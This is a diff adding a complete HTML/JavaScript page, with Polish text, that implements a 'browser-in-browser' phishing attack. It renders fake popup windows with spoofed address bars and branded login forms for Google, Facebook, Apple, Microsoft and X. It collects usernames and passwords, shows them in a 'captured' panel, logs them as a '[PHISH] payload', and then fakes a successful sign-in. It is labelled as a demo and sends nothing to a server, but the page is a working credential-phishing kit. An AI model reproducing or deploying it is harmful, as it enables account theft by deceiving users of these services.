@@ -1,0 +1,755 @@
+<!DOCTYPE html>
+<html lang="pl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Konto Demo – panel logowania</title>
+<style>
+/* ============================================================
+   0. BAZA
+   ============================================================ */
+* { box-sizing: border-box; }
+html, body { height: 100%; }
+body {
+  margin: 0;
+  font-family: "Segoe UI", Roboto, Arial, sans-serif;
+  background: #0f1420; color: #e8eaed;
+  overflow: hidden;
+}
+
+/* ============================================================
+   1. STRONA DOCELOWA
+   ============================================================ */
+.site {
+  position: fixed; inset: 0;
+  display: grid; grid-template-rows: auto 1fr;
+  background:
+    radial-gradient(900px 500px at 20% -10%, #1c2a4a 0%, transparent 60%),
+    radial-gradient(700px 400px at 90% 110%, #1a3a33 0%, transparent 60%),
+    #0f1420;
+}
+.site-top {
+  display: flex; align-items: center; justify-content: space-between;
+  padding: 18px 28px; border-bottom: 1px solid #1e2637;
+}
+.brand { display: flex; align-items: center; gap: 10px; font-weight: 700; letter-spacing: .4px; }
+.brand-mark {
+  width: 30px; height: 30px; border-radius: 8px;
+  background: linear-gradient(135deg, #34a853, #1a73e8);
+  display: grid; place-items: center; font-size: 15px; color: #fff;
+}
+.site-main { display: grid; place-items: center; padding: 24px; overflow: auto; }
+.panel {
+  width: min(430px, 100%);
+  background: #151b28; border: 1px solid #232c3f; border-radius: 16px;
+  padding: 32px 28px; box-shadow: 0 30px 70px rgba(0,0,0,.5);
+}
+.panel h1 { margin: 0 0 8px; font-size: 21px; font-weight: 650; text-align: center; }
+.panel > p { margin: 0 0 22px; color: #9aa4b8; font-size: 13.5px; line-height: 1.55; text-align: center; }
+
+.providers { display: grid; gap: 10px; }
+.prov {
+  display: flex; align-items: center; gap: 12px;
+  padding: 12px 14px;
+  background: #fff; color: #1f2430;
+  border: 1px solid #dadce0; border-radius: 9px;
+  font: 600 14.5px/1 inherit; cursor: pointer;
+  transition: box-shadow .16s, transform .16s;
+}
+.prov:hover { box-shadow: 0 6px 18px rgba(0,0,0,.35); transform: translateY(-1px); }
+.prov:active { transform: translateY(0); }
+.prov svg { width: 20px; height: 20px; flex: none; }
+.prov .chev { margin-left: auto; color: #9aa4b8; font-size: 15px; }
+.hint { margin-top: 16px; font-size: 11.5px; color: #6b7488; text-align: center; }
+
+/* panel przechwyconych danych */
+.capture {
+  position: fixed; left: 18px; bottom: 18px; width: 300px;
+  background: #0b1017; border: 1px solid #1e2a1f; border-radius: 12px;
+  font-family: ui-monospace, Consolas, monospace; font-size: 11.5px;
+  overflow: hidden; box-shadow: 0 20px 50px rgba(0,0,0,.55);
+}
+.capture-head {
+  display: flex; justify-content: space-between; align-items: center;
+  padding: 8px 12px; background: #101a12; color: #5fd08a;
+  letter-spacing: .5px; text-transform: uppercase; font-size: 10.5px;
+  border-bottom: 1px solid #1e2a1f;
+}
+.capture pre {
+  margin: 0; padding: 12px; color: #9fe6b8;
+  white-space: pre-wrap; word-break: break-all; min-height: 84px;
+}
+
+.toast {
+  position: fixed; left: 50%; bottom: 26px; transform: translate(-50%, 20px);
+  background: #1a73e8; color: #fff; padding: 12px 20px; border-radius: 8px;
+  font-size: 14px; font-weight: 600; opacity: 0; pointer-events: none;
+  transition: opacity .25s, transform .25s; z-index: 9999;
+}
+.toast.on { opacity: 1; transform: translate(-50%, 0); }
+
+/* ============================================================
+   2. OKNO BROWSER-IN-BROWSER
+   ============================================================ */
+.bib-overlay {
+  position: fixed; inset: 0; z-index: 100;
+  background: rgba(4, 7, 12, .55); backdrop-filter: blur(2px);
+  display: flex; align-items: center; justify-content: center; padding: 20px;
+  animation: fade .18s ease-out;
+}
+@keyframes fade { from { opacity: 0 } to { opacity: 1 } }
+
+.bib-window {
+  --btn: #1a73e8;
+  --btn-hover: #1b66c9;
+  --ring: #1a73e8;
+  width: 620px; max-width: 100%; height: 700px; max-height: 100%;
+  display: flex; flex-direction: column;
+  background: #fff; border-radius: 10px; overflow: hidden;
+  box-shadow: 0 0 0 1px rgba(0,0,0,.28), 0 32px 90px rgba(0,0,0,.6);
+  animation: pop .22s cubic-bezier(.2,.9,.3,1.2);
+  will-change: transform;
+}
+@keyframes pop { from { opacity: 0; transform: scale(.96) translateY(8px) } to { opacity: 1; transform: none } }
+
+.bib-titlebar {
+  display: flex; align-items: flex-end; gap: 10px;
+  padding: 8px 10px 0; background: #dfe1e5;
+  user-select: none; cursor: grab;
+}
+.bib-titlebar:active { cursor: grabbing; }
+.bib-dots { display: flex; gap: 8px; padding: 0 4px 10px; flex: none; }
+.bib-dots span { width: 12px; height: 12px; border-radius: 50%; display: block; }
+.bib-dots span:nth-child(1) { background: #ff5f57; }
+.bib-dots span:nth-child(2) { background: #febc2e; }
+.bib-dots span:nth-child(3) { background: #28c840; }
+
+.bib-tabstrip { display: flex; align-items: flex-end; gap: 3px; flex: 1; min-width: 0; }
+.bib-tab {
+  display: flex; align-items: center; gap: 8px;
+  height: 34px; padding: 0 10px; max-width: 240px; min-width: 0;
+  background: #fff; border-radius: 9px 9px 0 0;
+  font-size: 12.5px; color: #3c4043;
+  box-shadow: 0 -1px 0 rgba(0,0,0,.06);
+}
+.bib-tab .favicon { width: 14px; height: 14px; flex: none; }
+.bib-tab-title { overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+.bib-tab-close {
+  border: 0; background: transparent; cursor: pointer;
+  font-size: 16px; line-height: 1; color: #5f6368;
+  width: 18px; height: 18px; border-radius: 50%; flex: none;
+  display: grid; place-items: center;
+}
+.bib-tab-close:hover { background: #e8eaed; }
+.bib-newtab { border: 0; background: transparent; cursor: pointer; color: #5f6368; font-size: 18px; padding: 0 8px 6px; }
+
+.bib-toolbar {
+  display: flex; align-items: center; gap: 6px;
+  padding: 7px 10px; background: #fff; border-bottom: 1px solid #e8eaed;
+}
+.tb-btn {
+  width: 30px; height: 30px; flex: none; border: 0; border-radius: 50%;
+  background: transparent; color: #5f6368; font-size: 15px;
+  cursor: pointer; display: grid; place-items: center;
+}
+.tb-btn:hover { background: #f1f3f4; }
+.tb-btn:disabled { opacity: .35; cursor: default; background: transparent; }
+
+.bib-url {
+  flex: 1; min-width: 0; display: flex; align-items: center; gap: 8px;
+  height: 32px; padding: 0 12px;
+  background: #f1f3f4; border: 1px solid #f1f3f4; border-radius: 20px;
+  font-size: 13px; color: #202124;
+}
+.bib-url:hover { background: #fff; border-color: #dadce0; }
+.bib-url .lock { flex: none; color: #5f6368; }
+.bib-url span { overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+.bib-url .path { color: #5f6368; }
+.bib-avatar {
+  width: 26px; height: 26px; flex: none; border-radius: 50%;
+  background: var(--btn); color: #fff;
+  display: grid; place-items: center; font-size: 12px; font-weight: 700;
+}
+
+.bib-viewport { flex: 1; min-height: 0; overflow: auto; background: #fff; }
+
+/* ============================================================
+   3. KARTA LOGOWANIA (wspólna dla wszystkich dostawców)
+   ============================================================ */
+.gpage {
+  min-height: 100%; display: flex; flex-direction: column; justify-content: center;
+  padding: 24px 16px 0;
+  font-family: Roboto, "Segoe UI", Arial, sans-serif; color: #202124;
+}
+.gcard {
+  width: 100%; max-width: 400px; margin: 0 auto;
+  border: 1px solid #dadce0; border-radius: 8px;
+  padding: 32px 32px 24px; background: #fff;
+}
+.glogo { display: flex; justify-content: center; margin-bottom: 14px; min-height: 42px; align-items: center; }
+.glogo svg { max-width: 100%; }
+.gcard h1 { margin: 0 0 6px; font-size: 21px; font-weight: 400; text-align: center; letter-spacing: -.2px; }
+.gsub { margin: 0 0 24px; text-align: center; font-size: 13.5px; color: #5f6368; }
+
+.gchip {
+  display: flex; align-items: center; justify-content: center; gap: 8px;
+  margin: 0 auto 22px; padding: 3px 10px 3px 4px;
+  border: 1px solid #dadce0; border-radius: 20px;
+  font-size: 13px; width: fit-content; max-width: 100%;
+}
+.gchip i {
+  width: 20px; height: 20px; border-radius: 50%; flex: none;
+  background: var(--btn); color: #fff;
+  display: grid; place-items: center; font-size: 11px; font-style: normal; font-weight: 700;
+}
+.gchip b { font-weight: 500; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+.gchip svg { flex: none; color: #5f6368; }
+
+.gfield { position: relative; margin-bottom: 8px; }
+.gfield input {
+  width: 100%; height: 54px; padding: 13px 14px;
+  font-size: 16px; font-family: inherit; color: #202124;
+  border: 1px solid #dadce0; border-radius: 4px; background: transparent;
+}
+.gfield input:focus { outline: none; border: 2px solid var(--ring); padding: 12px 13px; }
+.gfield input.err { border: 2px solid #d93025; padding: 12px 13px; }
+.gfield label {
+  position: absolute; left: 10px; top: 16px; padding: 0 4px;
+  background: #fff; color: #5f6368; font-size: 16px;
+  pointer-events: none; transition: top .12s, font-size .12s, color .12s;
+}
+.gfield input:focus + label,
+.gfield input:not(:placeholder-shown) + label { top: -8px; font-size: 12px; }
+.gfield input:focus + label { color: var(--ring); }
+
+.gerr { font-size: 12px; color: #d93025; margin: 2px 0 0; display: none; }
+.gerr.on { display: block; }
+
+.grow { display: flex; align-items: center; gap: 10px; margin: 14px 0 4px; font-size: 14px; }
+.gcheck { width: 16px; height: 16px; accent-color: var(--btn); }
+
+.glink { display: inline-block; margin: 12px 0 0; color: #1a73e8; font-size: 14px; font-weight: 500; text-decoration: none; }
+.glink:hover { text-decoration: underline; }
+.gtext { font-size: 13.5px; margin: 18px 0 0; }
+.gtext a { color: #1a73e8; font-weight: 500; text-decoration: none; }
+.gtext a:hover { text-decoration: underline; }
+
+.gactions { display: flex; align-items: center; justify-content: space-between; gap: 12px; margin-top: 28px; }
+.gbtn {
+  position: relative; min-width: 96px; height: 38px; padding: 0 22px;
+  border: 0; border-radius: 4px; background: var(--btn); color: #fff;
+  font-size: 14px; font-weight: 500; font-family: inherit; cursor: pointer;
+}
+.gbtn:hover { background: var(--btn-hover); box-shadow: 0 1px 3px rgba(60,64,67,.3); }
+.gbtn:disabled { cursor: default; }
+.gbtn .spin {
+  position: absolute; inset: 0; margin: auto; width: 18px; height: 18px;
+  border: 2px solid rgba(255,255,255,.35); border-top-color: #fff;
+  border-radius: 50%; animation: rot .7s linear infinite; display: none;
+}
+.gbtn.busy .spin { display: block; }
+.gbtn.busy .txt { visibility: hidden; }
+@keyframes rot { to { transform: rotate(360deg) } }
+
+.gfooter {
+  display: flex; align-items: center; justify-content: space-between; gap: 16px;
+  max-width: 400px; width: 100%; margin: 14px auto 0; padding: 14px 4px;
+  font-size: 12px; color: #5f6368;
+}
+.gfooter select { border: 0; background: transparent; font-size: 12px; color: #5f6368; font-family: inherit; }
+.gfooter nav { display: flex; gap: 14px; flex-wrap: wrap; }
+.gfooter a { color: #5f6368; text-decoration: none; }
+
+.gdone { text-align: center; padding: 20px; }
+.gdone h2 { font-size: 20px; font-weight: 400; margin: 18px 0 6px; }
+.gdone p { font-size: 14px; color: #5f6368; margin: 0; }
+.bigspin {
+  width: 34px; height: 34px; margin: 0 auto;
+  border: 3px solid #e8eaed; border-top-color: var(--btn);
+  border-radius: 50%; animation: rot .8s linear infinite;
+}
+.is-hidden { display: none !important; }
+
+@media (max-width: 640px) {
+  .bib-overlay { padding: 0; }
+  .bib-window { width: 100%; height: 100%; border-radius: 0; }
+  .capture { display: none; }
+}
+</style>
+</head>
+<body>
+
+<header class="site-top">
+  <div class="brand"><span class="brand-mark">V</span> Konto Demo</div>
+  <div style="font-size:13px;color:#8b94a8">Bezpieczny panel klienta</div>
+</header>
+
+<main class="site-main">
+  <div class="panel">
+    <h1>Wybierz sposób logowania</h1>
+    <p>Użyj konta Google, Facebook, Apple, Microsoft lub X, aby kontynuować.</p>
+    <div class="providers" id="providers"></div>
+    <div class="hint">Demo techniki browser-in-browser</div>
+  </div>
+</main>
+
+<div class="capture">
+  <div class="capture-head"><span>captured</span><span id="capTime">—</span></div>
+  <pre id="capBody">// brak danych</pre>
+</div>
+
+<div class="toast" id="toast">Zalogowano</div>
+
+<!-- ========== okno BiB ========== -->
+<div class="bib-overlay is-hidden" id="overlay">
+  <div class="bib-window" id="bibWindow" role="dialog" aria-modal="true">
+
+    <div class="bib-titlebar" id="dragHandle">
+      <div class="bib-dots"><span></span><span></span><span></span></div>
+      <div class="bib-tabstrip">
+        <div class="bib-tab">
+          <span class="favicon" id="tabFavicon"></span>
+          <span class="bib-tab-title" id="tabTitle">Logowanie</span>
+          <button class="bib-tab-close" id="closeBtn" aria-label="Zamknij kartę">×</button>
+        </div>
+        <button class="bib-newtab" aria-label="Nowa karta">+</button>
+      </div>
+    </div>
+
+    <div class="bib-toolbar">
+      <button class="tb-btn" id="backBtn" aria-label="Wstecz">←</button>
+      <button class="tb-btn" aria-label="Dalej" disabled>→</button>
+      <button class="tb-btn" id="reloadBtn" aria-label="Odśwież">⟳</button>
+      <div class="bib-url">
+        <svg class="lock" width="13" height="13" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true">
+          <path d="M12 2a5 5 0 0 0-5 5v3H6a2 2 0 0 0-2 2v8a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2v-8a2 2 0 0 0-2-2h-1V7a5 5 0 0 0-5-5zm3 8H9V7a3 3 0 0 1 6 0v3z"/>
+        </svg>
+        <span id="urlHost"></span>
+      </div>
+      <button class="tb-btn" aria-label="Menu">⋮</button>
+      <div class="bib-avatar" id="avatar">?</div>
+    </div>
+
+    <div class="bib-viewport">
+      <div class="gpage">
+
+        <!-- karta logowania -->
+        <div class="gview" id="viewAuth">
+          <div class="gcard">
+            <div class="glogo" id="logo"></div>
+            <h1 id="cardTitle">Zaloguj się</h1>
+            <p class="gsub" id="cardSub"></p>
+
+            <div class="gchip is-hidden" id="chip">
+              <i id="chipLetter">?</i>
+              <b id="chipValue">—</b>
+              <svg width="12" height="12" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M7 10l5 5 5-5z"/></svg>
+            </div>
+
+            <form id="authForm" novalidate>
+              <div class="gfield">
+                <input id="ident" type="text" placeholder=" " autocomplete="username" spellcheck="false" autocapitalize="none" required>
+                <label for="ident" id="identLabel">Adres e-mail lub numer telefonu</label>
+              </div>
+              <p class="gerr" id="identErr">Podaj prawidłowy adres e-mail lub numer telefonu.</p>
+
+              <div class="gfield is-hidden" id="passWrap">
+                <input id="password" type="password" placeholder=" " autocomplete="current-password" required>
+                <label for="password">Wpisz hasło</label>
+              </div>
+              <p class="gerr" id="passErr">Wpisz hasło.</p>
+
+              <label class="grow is-hidden" id="showWrap">
+                <input class="gcheck" type="checkbox" id="showPass"> Pokaż hasło
+              </label>
+
+              <a class="glink" href="#" id="forgotLink" data-noop>Nie pamiętasz hasła?</a>
+              <p class="gtext is-hidden" id="signupText">Nie masz konta? <a href="#" data-noop>Utwórz konto</a></p>
+
+              <div class="gactions">
+                <a class="glink is-hidden" href="#" id="switchLink" data-noop style="margin:0">Użyj innego konta</a>
+                <span id="actionsSpacer"></span>
+                <button class="gbtn" type="submit" id="submitBtn"><span class="txt" id="submitTxt">Dalej</span><span class="spin"></span></button>
+              </div>
+            </form>
+          </div>
+
+          <footer class="gfooter">
+            <select aria-label="Język"><option>Polski</option><option>English (US)</option><option>Deutsch</option></select>
+            <nav id="footLinks"><a href="#" data-noop>Pomoc</a><a href="#" data-noop>Prywatność</a><a href="#" data-noop>Warunki</a></nav>
+          </footer>
+        </div>
+
+        <!-- przekierowanie -->
+        <div class="gview is-hidden" id="viewDone">
+          <div class="gdone">
+            <div class="bigspin"></div>
+            <h2 id="doneTitle">Trwa przekierowanie</h2>
+            <p>Za chwilę wrócisz do aplikacji.</p>
+          </div>
+        </div>
+
+      </div>
+    </div>
+  </div>
+</div>
+
+<script>
+/* ============================================================
+   Ikony dostawców
+   ============================================================ */
+const ICON = {
+  google: `<svg viewBox="0 0 48 48" aria-hidden="true">
+    <path fill="#EA4335" d="M24 9.5c3.5 0 6.6 1.2 9 3.6l6.7-6.7C35.6 2.6 30.2 0 24 0 14.6 0 6.4 5.4 2.5 13.2l7.8 6.1C12.2 13.4 17.6 9.5 24 9.5z"/>
+    <path fill="#4285F4" d="M46.5 24.5c0-1.6-.1-3.2-.4-4.7H24v9h12.7c-.6 3-2.3 5.6-4.9 7.3l7.6 5.9c4.4-4.1 7.1-10.1 7.1-17.5z"/>
+    <path fill="#FBBC05" d="M10.3 28.7A14.6 14.6 0 0 1 9.5 24c0-1.6.3-3.2.8-4.7l-7.8-6.1A24 24 0 0 0 0 24c0 3.9.9 7.5 2.5 10.8l7.8-6.1z"/>
+    <path fill="#34A853" d="M24 48c6.5 0 12-2.1 16-5.8l-7.6-5.9c-2.1 1.4-4.9 2.3-8.4 2.3-6.4 0-11.8-3.9-13.7-9.8l-7.8 6.1C6.4 42.6 14.6 48 24 48z"/></svg>`,
+  facebook: `<svg viewBox="0 0 24 24" aria-hidden="true">
+    <circle cx="12" cy="12" r="12" fill="#1877f2"/>
+    <path fill="#fff" d="M15.7 12.5h-2.3V21h-3v-8.5H8.9V10h1.5V8.4c0-2 1-3.2 3.3-3.2h2v2.5h-1.3c-.8 0-1 .3-1 1V10h2.3l-.2 2.5z"/></svg>`,
+  apple: `<svg viewBox="0 0 24 24" fill="#111" aria-hidden="true">
+    <path d="M16.4 12.7c0-2 1.6-3 1.7-3.1-.9-1.4-2.4-1.6-2.9-1.6-1.2-.1-2.4.7-3 .7-.6 0-1.6-.7-2.6-.7-1.3 0-2.6.8-3.3 2-1.4 2.4-.4 6 1 8 .7 1 1.4 2 2.5 2 1 0 1.3-.6 2.5-.6s1.5.6 2.5.6c1 0 1.7-1 2.3-2 .5-.7.7-1.1 1-1.9-2.6-1-2.7-3.4-2.7-3.4z"/>
+    <path d="M14.6 6.4c.5-.6.8-1.5.7-2.4-.8.1-1.8.6-2.3 1.2-.5.5-.9 1.4-.8 2.3.9 0 1.8-.5 2.4-1.1z"/></svg>`,
+  microsoft: `<svg viewBox="0 0 24 24" aria-hidden="true">
+    <rect x="2" y="2" width="9" height="9" fill="#f25022"/>
+    <rect x="13" y="2" width="9" height="9" fill="#7fba00"/>
+    <rect x="2" y="13" width="9" height="9" fill="#00a4ef"/>
+    <rect x="13" y="13" width="9" height="9" fill="#ffb900"/></svg>`,
+  x: `<svg viewBox="0 0 24 24" fill="#000" aria-hidden="true">
+    <path d="M17.5 3h3l-6.6 7.6L21.7 21h-5.9l-4.6-6-5.3 6H2.8l7-8L2.5 3h6l4.2 5.6L17.5 3zm-1 16.2h1.6L7.6 4.7H5.9l10.6 14.5z"/></svg>`
+};
+
+/* ============================================================
+   Konfiguracja dostawców
+   ============================================================ */
+const PROVIDERS = {
+  google: {
+    name: "Google", letter: "G", twoStep: true,
+    host: "accounts.google.com", path: "/v3/signin/identifier",
+    tab: "Zaloguj się – Konta Google",
+    title: "Zaloguj się", sub: "Użyj konta Google",
+    identLabel: "Adres e-mail lub numer telefonu",
+    btn1: "Dalej", btn2: "Dalej",
+    logo: `<div style="transform:scale(1)">${ICON.google}</div>`,
+    logoW: 42, signup: true, brand: "#1a73e8", hover: "#1b66c9",
+    foot: ["Pomoc", "Prywatność", "Warunki"]
+  },
+  facebook: {
+    name: "Facebook", letter: "f", twoStep: false,
+    host: "www.facebook.com", path: "/login/device-based/regular",
+    tab: "Zaloguj się na Facebooku",
+    title: "Zaloguj się do Facebooka", sub: "",
+    identLabel: "E-mail lub numer telefonu",
+    btn1: "Zaloguj się",
+    logo: `<div style="transform:scale(2.4)">${ICON.facebook}</div>`,
+    logoW: 22, signup: true, brand: "#1877f2", hover: "#166fe5",
+    foot: ["Polski", "Pomoc", "Prywatność", "Warunki"]
+  },
+  apple: {
+    name: "Apple", letter: "A", twoStep: false,
+    host: "appleid.apple.com", path: "/auth/authorize",
+    tab: "Zaloguj się w Apple ID",
+    title: "Zaloguj się w Apple ID", sub: "Użyj swojego Apple ID, aby kontynuować",
+    identLabel: "E-mail lub numer telefonu",
+    btn1: "Kontynuuj",
+    logo: `<div style="transform:scale(1.8)">${ICON.apple}</div>`,
+    logoW: 24, signup: true, brand: "#111111", hover: "#000000",
+    foot: ["Pomoc", "Prywatność", "Warunki"]
+  },
+  microsoft: {
+    name: "Microsoft", letter: "M", twoStep: false,
+    host: "login.microsoftonline.com", path: "/common/oauth2/authorize",
+    tab: "Zaloguj się – konto Microsoft",
+    title: "Zaloguj się", sub: "",
+    identLabel: "E-mail, telefon lub Skype",
+    btn1: "Dalej",
+    logo: `<div style="transform:scale(1.6)">${ICON.microsoft}</div>`,
+    logoW: 24, signup: true, brand: "#0067b8", hover: "#005da6",
+    foot: ["Pomoc", "Prywatność", "Warunki"]
+  },
+  x: {
+    name: "X", letter: "X", twoStep: false,
+    host: "x.com", path: "/i/oauth2/authorize",
+    tab: "Zaloguj się w X",
+    title: "Zaloguj się w X", sub: "",
+    identLabel: "E-mail lub numer telefonu",
+    btn1: "Zaloguj się",
+    logo: `<div style="transform:scale(1.7)">${ICON.x}</div>`,
+    logoW: 24, signup: true, brand: "#0f1419", hover: "#272c30",
+    foot: ["Pomoc", "Prywatność", "Warunki"]
+  }
+};
+
+/* ============================================================
+   Stan
+   ============================================================ */
+const $ = (id) => document.getElementById(id);
+const captured = { provider: "", kind: "", identifier: "", password: "", ts: null };
+let current = null;
+let step = 1;
+
+const overlay = $("overlay"), bibWindow = $("bibWindow");
+const viewAuth = $("viewAuth"), viewDone = $("viewDone");
+const ident = $("ident"), password = $("password");
+
+/* ============================================================
+   Walidacja: e-mail LUB telefon
+   ============================================================ */
+const RE_EMAIL = /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/;
+
+function classify(raw) {
+  const v = raw.trim();
+  if (!v) return null;
+  if (v.includes("@")) return RE_EMAIL.test(v) ? "email" : null;
+
+  // telefon: opcjonalny +, cyfry, spacje, myślniki, nawiasy, kropki
+  if (!/^\+?[\d\s\-().]{6,22}$/.test(v)) return null;
+  const digits = v.replace(/\D/g, "");
+  if (digits.length < 7 || digits.length > 15) return null;
+  if (/^0+$/.test(digits)) return null;
+  return "phone";
+}
+
+/* ============================================================
+   Render listy dostawców na stronie
+   ============================================================ */
+$("providers").innerHTML = Object.entries(PROVIDERS).map(([k, p]) => `
+  <button class="prov" data-provider="${k}">
+    ${ICON[k].replace("<svg ", `<svg width="20" height="20" `)}
+    <span>Kontynuuj z ${p.name}</span>
+    <span class="chev">›</span>
+  </button>`).join("");
+
+$("providers").addEventListener("click", (e) => {
+  const b = e.target.closest("[data-provider]");
+  if (b) openProvider(b.dataset.provider);
+});
+
+/* ============================================================
+   Otwarcie okna dla dostawcy
+   ============================================================ */
+function openProvider(key) {
+  const p = PROVIDERS[key];
+  current = key;
+  step = 1;
+
+  // chrome okna
+  $("tabFavicon").innerHTML = ICON[key];
+  $("tabTitle").textContent = p.tab;
+  $("urlHost").innerHTML = `${p.host}<span class="path">${p.path}</span>`;
+  $("avatar").textContent = p.letter;
+  bibWindow.style.setProperty("--btn", p.brand);
+  bibWindow.style.setProperty("--btn-hover", p.hover);
+  bibWindow.style.setProperty("--ring", p.brand);
+
+  // karta
+  $("logo").innerHTML = p.logo;
+  $("cardTitle").textContent = p.title;
+  $("cardSub").textContent = p.sub;
+  $("cardSub").classList.toggle("is-hidden", !p.sub);
+  $("identLabel").textContent = p.identLabel;
+  $("submitTxt").textContent = p.btn1;
+  $("footLinks").innerHTML = p.foot.map(f => `<a href="#" data-noop>${f}</a>`).join("");
+  $("signupText").classList.toggle("is-hidden", !p.signup);
+  $("forgotLink").classList.toggle("is-hidden", !p.twoStep);
+  $("doneTitle").textContent = `Trwa przekierowanie do ${p.name}`;
+
+  $("chip").classList.add("is-hidden");
+  $("switchLink").classList.add("is-hidden");
+  $("passWrap").classList.toggle("is-hidden", p.twoStep);
+  $("showWrap").classList.toggle("is-hidden", p.twoStep);
+  $("identErr").classList.remove("on");
+  $("passErr").classList.remove("on");
+  $("ident").classList.remove("err");
+  $("password").classList.remove("err");
+
+  $("authForm").reset();
+  password.type = "password";
+  viewAuth.classList.remove("is-hidden");
+  viewDone.classList.add("is-hidden");
+  overlay.classList.remove("is-hidden");
+
+  document.querySelectorAll("[data-noop]").forEach(a =>
+    a.addEventListener("click", ev => ev.preventDefault())
+  );
+
+  setTimeout(() => ident.focus(), 250);
+}
+
+function closeWindow() {
+  overlay.classList.add("is-hidden");
+  current = null;
+  step = 1;
+}
+
+/* ============================================================
+   Submit — obsługa obu trybów
+   ============================================================ */
+$("authForm").addEventListener("submit", (e) => {
+  e.preventDefault();
+  if (!current) return;
+  const p = PROVIDERS[current];
+
+  // --- walidacja identyfikatora ---
+  const kind = classify(ident.value);
+  if (!kind) {
+    ident.classList.add("err");
+    $("identErr").classList.add("on");
+    ident.focus();
+    return;
+  }
+  ident.classList.remove("err");
+  $("identErr").classList.remove("on");
+
+  // --- krok 1 dostawcy dwuetapowego: przejdź do hasła ---
+  if (p.twoStep && step === 1) {
+    captured.provider = p.name;
+    captured.kind = kind;
+    captured.identifier = ident.value.trim();
+    updateCapture();
+
+    const btn = $("submitBtn");
+    btn.classList.add("busy");
+    setTimeout(() => {
+      btn.classList.remove("busy");
+      step = 2;
+      $("chip").classList.remove("is-hidden");
+      $("chipLetter").textContent = p.letter;
+      $("chipValue").textContent = ident.value.trim();
+      $("passWrap").classList.remove("is-hidden");
+      $("showWrap").classList.remove("is-hidden");
+      $("switchLink").classList.remove("is-hidden");
+      $("forgotLink").classList.remove("is-hidden");
+      $("submitTxt").textContent = p.btn2;
+      ident.readOnly = true;
+      setTimeout(() => password.focus(), 120);
+    }, 800);
+    return;
+  }
+
+  // --- hasło ---
+  if (!password.value) {
+    password.classList.add("err");
+    $("passErr").classList.add("on");
+    password.focus();
+    return;
+  }
+  password.classList.remove("err");
+  $("passErr").classList.remove("on");
+
+  finish(kind, p);
+});
+
+function finish(kind, p) {
+  captured.provider = p.name;
+  captured.kind = kind;
+  captured.identifier = ident.value.trim();
+  captured.password = password.value;
+  captured.ts = new Date().toISOString();
+  updateCapture();
+
+  console.log("%c[PHISH] payload", "color:#1a73e8;font-weight:bold", captured);
+
+  const btn = $("submitBtn");
+  btn.classList.add("busy");
+  setTimeout(() => {
+    viewAuth.classList.add("is-hidden");
+    viewDone.classList.remove("is-hidden");
+    setTimeout(() => {
+      closeWindow();
+      showToast(`Zalogowano przez ${p.name}`);
+    }, 1700);
+  }, 900);
+}
+
+/* ============================================================
+   Przełączniki
+   ============================================================ */
+$("showPass").addEventListener("change", (e) => {
+  password.type = e.target.checked ? "text" : "password";
+});
+
+$("switchLink").addEventListener("click", (e) => {
+  e.preventDefault();
+  const key = current;
+  if (!key) return;
+  ident.readOnly = false;
+  ident.value = "";
+  password.value = "";
+  $("showPass").checked = false;
+  openProvider(key);
+});
+
+$("closeBtn").addEventListener("click", closeWindow);
+$("reloadBtn").addEventListener("click", () => { if (current) { const k = current; openProvider(k); } });
+$("backBtn").addEventListener("click", () => {
+  if (!current) return;
+  if (PROVIDERS[current].twoStep && step === 2) {
+    step = 1;
+    ident.readOnly = false;
+    $("chip").classList.add("is-hidden");
+    $("passWrap").classList.add("is-hidden");
+    $("showWrap").classList.add("is-hidden");
+    $("switchLink").classList.add("is-hidden");
+    $("submitTxt").textContent = PROVIDERS[current].btn1;
+  }
+});
+
+document.addEventListener("keydown", (e) => {
+  if (e.key === "Escape" && !overlay.classList.contains("is-hidden")) closeWindow();
+});
+
+/* ============================================================
+   Panel przechwyconych danych
+   ============================================================ */
+function updateCapture() {
+  $("capTime").textContent = new Date().toLocaleTimeString("pl-PL");
+  $("capBody").textContent =
+    "provider : " + (captured.provider || "—") + "\n" +
+    "type     : " + (captured.kind || "—") + "\n" +
+    "ident    : " + (captured.identifier || "—") + "\n" +
+    "password : " + (captured.password || "—");
+}
+
+function showToast(msg) {
+  const el = $("toast");
+  el.textContent = msg;
+  el.classList.add("on");
+  setTimeout(() => el.classList.remove("on"), 2600);
+}
+
+/* ============================================================
+   Przeciąganie okna
+   ============================================================ */
+(() => {
+  const handle = $("dragHandle");
+  let dragging = false, sx = 0, sy = 0, ox = 0, oy = 0;
+
+  handle.addEventListener("pointerdown", (e) => {
+    if (e.target.closest("button")) return;
+    dragging = true;
+    sx = e.clientX; sy = e.clientY;
+    const r = bibWindow.getBoundingClientRect();
+    ox = r.left; oy = r.top;
+    bibWindow.style.transform = "none";
+    handle.setPointerCapture(e.pointerId);
+  });
+
+  handle.addEventListener("pointermove", (e) => {
+    if (!dragging) return;
+    const w = bibWindow.offsetWidth, h = bibWindow.offsetHeight;
+    let x = ox + (e.clientX - sx), y = oy + (e.clientY - sy);
+    x = Math.max(0, Math.min(x, innerWidth - w));
+    y = Math.max(0, Math.min(y, innerHeight - h));
+    bibWindow.style.position = "fixed";
+    bibWindow.style.left = x + "px";
+    bibWindow.style.top = y + "px";
+    bibWindow.style.margin = "0";
+  });
+
+  handle.addEventListener("pointerup", () => { dragging = false; });
+  handle.addEventListener("pointercancel", () => { dragging = false; });
+})();
+</script>
+</body>
+</html>
